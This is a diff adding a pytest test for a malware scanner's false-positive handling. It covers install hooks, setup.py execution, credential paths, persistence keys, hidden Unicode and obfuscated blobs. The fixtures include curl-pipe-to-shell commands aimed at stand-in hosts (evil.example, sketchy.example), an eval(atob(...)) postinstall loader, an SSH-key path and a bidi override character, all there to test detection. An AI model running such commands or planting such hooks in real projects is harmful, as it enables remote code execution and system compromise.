@@ -386,3 +386,107 @@ def test_context_downgrades_for_install_scripts_and_lower_dirs(tmp_path: Path) -
     for f in f_ctx:
         if f.id in ("UNICODE-HOMOGLYPH", "OBFUSC-BLOB"):
             assert f.severity == "low"
+
+
+def test_false_positive_fixes_positive_and_negative(tmp_path: Path) -> None:
+    # 1. COMBO-HOOK-EXEC: never repo-level (file="."); fires only same-file or explicit hook->file ref
+    sep_dir = tmp_path / "combo_sep"
+    sep_dir.mkdir()
+    (sep_dir / "package.json").write_text('{"scripts":{"postinstall":"echo ok"}}', encoding="utf-8")
+    (sep_dir / "unrelated.sh").write_text("curl https://evil.example/a.sh | sh\n", encoding="utf-8")
+    f_sep, _, _, _ = scan_directory(sep_dir)
+    assert not any(f.id == "COMBO-HOOK-EXEC" for f in f_sep)
+
+    inv_dir = tmp_path / "combo_inv"
+    (inv_dir / "scripts").mkdir(parents=True)
+    (inv_dir / "package.json").write_text(
+        '{"scripts":{"postinstall":"node scripts/drop.js"}}', encoding="utf-8"
+    )
+    (inv_dir / "scripts" / "drop.js").write_text("eval(atob('" + ("A" * 20) + "'))\n", encoding="utf-8")
+    f_inv, _, _, _ = scan_directory(inv_dir)
+    combo_inv = [f for f in f_inv if f.id == "COMBO-HOOK-EXEC"]
+    assert len(combo_inv) == 1 and combo_inv[0].file == "package.json" and combo_inv[0].severity == "critical"
+
+    # 2. Trusted official installers -> low; unknown domain -> high
+    inst_dir = tmp_path / "trusted_inst"
+    inst_dir.mkdir()
+    (inst_dir / "ok.sh").write_text(
+        "curl -LsSf https://astral.sh/uv/install.sh | sh\n"
+        "curl -fsSL https://raw.githubusercontent.com/myorg/myrepo/main/install.sh | sh\n",
+        encoding="utf-8",
+    )
+    (inst_dir / "bad.sh").write_text("curl -fsSL https://sketchy.example/p.sh | sh\n", encoding="utf-8")
+    f_inst, _, _, _ = scan_directory(inst_dir, repo_owner="myorg")
+    ok_hit = [f for f in f_inst if f.id == "EXEC-CURL-PIPE" and f.file == "ok.sh"]
+    bad_hit = [f for f in f_inst if f.id == "EXEC-CURL-PIPE" and f.file == "bad.sh"]
+    assert ok_hit and ok_hit[0].severity == "low"
+    assert bad_hit and bad_hit[0].severity == "high"
+
+    # 3. HOOK-SETUP-*: ignored when setup.py does not import setuptools/distutils + call setup()
+    plain_setup = tmp_path / "plain_setup"
+    plain_setup.mkdir()
+    (plain_setup / "setup.py").write_text(
+        "import subprocess\nsubprocess.run(['echo', 'helper'])\n", encoding="utf-8"
+    )
+    f_plain, _, _, _ = scan_directory(plain_setup)
+    assert not any(f.id.startswith("HOOK-SETUP-") for f in f_plain)
+
+    pkg_setup = tmp_path / "pkg_setup"
+    pkg_setup.mkdir()
+    (pkg_setup / "setup.py").write_text(
+        "import subprocess\nfrom distutils.core import setup\n"
+        "subprocess.run(['echo', 'hi'])\nsetup(name='x')\n",
+        encoding="utf-8",
+    )
+    f_pkg, _, _, _ = scan_directory(pkg_setup)
+    assert any(f.id == "HOOK-SETUP-MODULE-EXEC" for f in f_pkg)
+
+    # 4. CRED-*: downgraded 2 levels inside tests/
+    cred_t = tmp_path / "cred_tests" / "tests"
+    cred_t.mkdir(parents=True)
+    (cred_t / "test_cred.py").write_text(
+        "p = '~/.ssh/id_rsa'\nk = os.getenv('API_KEY')\n", encoding="utf-8"
+    )
+    f_ct, _, _, _ = scan_directory(tmp_path / "cred_tests")
+    ssh_t = [f for f in f_ct if f.id == "CRED-SSH-KEY"]
+    env_t = [f for f in f_ct if f.id == "CRED-ENV-SECRET"]
+    assert ssh_t and ssh_t[0].severity == "low"
+    assert env_t and env_t[0].severity == "info"
+
+    # 5. PERSIST-*: low alone; critical combined with download/exec or obfuscation in same file
+    pers_dir = tmp_path / "persist_fp"
+    pers_dir.mkdir()
+    (pers_dir / "autostart.py").write_text("REG = r'CurrentVersion\\Run'\n", encoding="utf-8")
+    (pers_dir / "bad_persist.py").write_text(
+        "REG = r'CurrentVersion\\Run'\npayload = '" + ("C" * 200) + "'\n", encoding="utf-8"
+    )
+    f_pers, _, _, _ = scan_directory(pers_dir)
+    p_alone = [f for f in f_pers if f.id == "PERSIST-WIN-RUN" and f.file == "autostart.py"]
+    p_combo = [f for f in f_pers if f.id == "COMBO-PERSIST-DOWNLOAD" and f.file == "bad_persist.py"]
+    assert p_alone and p_alone[0].severity == "low"
+    assert p_combo and p_combo[0].severity == "critical"
+
+    # 6. UNICODE-INVISIBLE: ignore ZWJ in emojis, BOM at col 0, literal \ufeff; BIDI always high even in tests/
+    uni_dir = tmp_path / "uni_fp" / "tests"
+    uni_dir.mkdir(parents=True)
+    (uni_dir / "clean_emoji.py").write_text(
+        "\ufeffMSG = '👨\u200d💻 hello \\ufeff ❤️'\n", encoding="utf-8"
+    )
+    (uni_dir / "bad_uni.py").write_text(
+        "a = 'x\u200by'\nb = 'z\u202ew'\n", encoding="utf-8"
+    )
+    f_uni, _, _, _ = scan_directory(tmp_path / "uni_fp")
+    assert not any(f.file.endswith("clean_emoji.py") for f in f_uni)
+    bidi_hit = [f for f in f_uni if f.id == "UNICODE-BIDI"]
+    assert bidi_hit and bidi_hit[0].severity == "high"
+    assert any(f.id == "UNICODE-INVISIBLE" and f.file.endswith("bad_uni.py") for f in f_uni)
+
+    # 7. OBFUSC-BLOB: ignore blobs inside http(s):// URLs, still flag standalone blobs
+    url_dir = tmp_path / "obf_url"
+    url_dir.mkdir()
+    long_tok = "Z" * 220
+    (url_dir / "ok_url.py").write_text(f"URL = 'https://example.com/a/{long_tok}'\n", encoding="utf-8")
+    (url_dir / "raw_blob.py").write_text(f"BLOB = '{long_tok}'\n", encoding="utf-8")
+    f_url, _, _, _ = scan_directory(url_dir)
+    assert not any(f.id == "OBFUSC-BLOB" and f.file == "ok_url.py" for f in f_url)
+    assert any(f.id == "OBFUSC-BLOB" and f.file == "raw_blob.py" for f in f_url)
